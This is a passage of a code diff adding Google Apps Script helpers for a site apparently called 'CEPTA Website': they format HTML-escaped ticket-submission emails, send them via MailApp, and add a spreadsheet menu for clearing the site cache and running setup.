+  return '<tr>' +
+    '<td style="padding:7px 14px 7px 0;color:#5d556e;vertical-align:top;white-space:nowrap;">' +
+      escapeHtml_(label) + '</td>' +
+    '<td style="padding:7px 0;vertical-align:top;">' + escapeHtml_(value) + '</td></tr>';
+}
+
+function block_(label, text) {
+  if (!text) return '';
+  return '<div style="margin-top:18px;padding-top:18px;border-top:1px solid #e0dcea;">' +
+    '<div style="font-size:11px;letter-spacing:.12em;text-transform:uppercase;color:#6d28d9;font-weight:700;margin-bottom:6px;">' +
+      escapeHtml_(label) + '</div>' +
+    '<div style="white-space:pre-wrap;">' + escapeHtml_(text) + '</div></div>';
+}
+
+function sendMail_(o) {
+  var blocks = (o.blocks || []).filter(Boolean)
+    .map(function (b) { return block_(b.label, b.text); }).join('');
+
+  var body =
+    '<div style="font-family:Helvetica,Arial,sans-serif;font-size:15px;line-height:1.55;color:#1c1527;max-width:640px;">' +
+      '<div style="background:#2d1b5e;color:#f0ebfa;padding:22px 24px;border-radius:12px 12px 0 0;">' +
+        '<div style="font-size:11px;letter-spacing:.16em;text-transform:uppercase;color:#c4b0f0;font-weight:700;">' +
+          escapeHtml_(o.heading) + '</div>' +
+        '<div style="font-size:24px;font-weight:700;margin-top:6px;letter-spacing:-.5px;">' +
+          escapeHtml_(o.ticketId) + '</div>' +
+      '</div>' +
+      '<div style="border:1px solid #e0dcea;border-top:0;border-radius:0 0 12px 12px;padding:22px 24px;">' +
+        '<p style="margin:0 0 4px;"><strong>' + escapeHtml_(o.who) + '</strong></p>' +
+        '<p style="margin:0 0 18px;color:#5d556e;font-size:13px;">Submitted ' + escapeHtml_(o.stamp) + '</p>' +
+        '<table style="border-collapse:collapse;width:100%;font-size:14px;">' + o.detail + '</table>' +
+        blocks +
+        '<p style="margin:22px 0 0;color:#5d556e;font-size:13px;">' + escapeHtml_(o.footer) + '</p>' +
+      '</div>' +
+    '</div>';
+
+  MailApp.sendEmail({
+    to: o.to, cc: o.cc, replyTo: o.replyTo,
+    subject: o.subject, htmlBody: body, name: 'CEPTA Website'
+  });
+}
+
+/* ------------------------------------------------------------------ */
+/* Spreadsheet menu                                                    */
+/* ------------------------------------------------------------------ */
+
+function clearCache() {
+  CacheService.getScriptCache().remove('payload');
+  SpreadsheetApp.getUi().alert('Cache cleared. The website will show your edits on the next page load.');
+}
+
+function onOpen() {
+  SpreadsheetApp.getUi()
+    .createMenu('CEPTA Website')
+    .addItem('Publish changes now', 'clearCache')
+    .addSeparator()
+    .addItem('First-time setup', 'setupSheet')
+    .addToUi();
+}
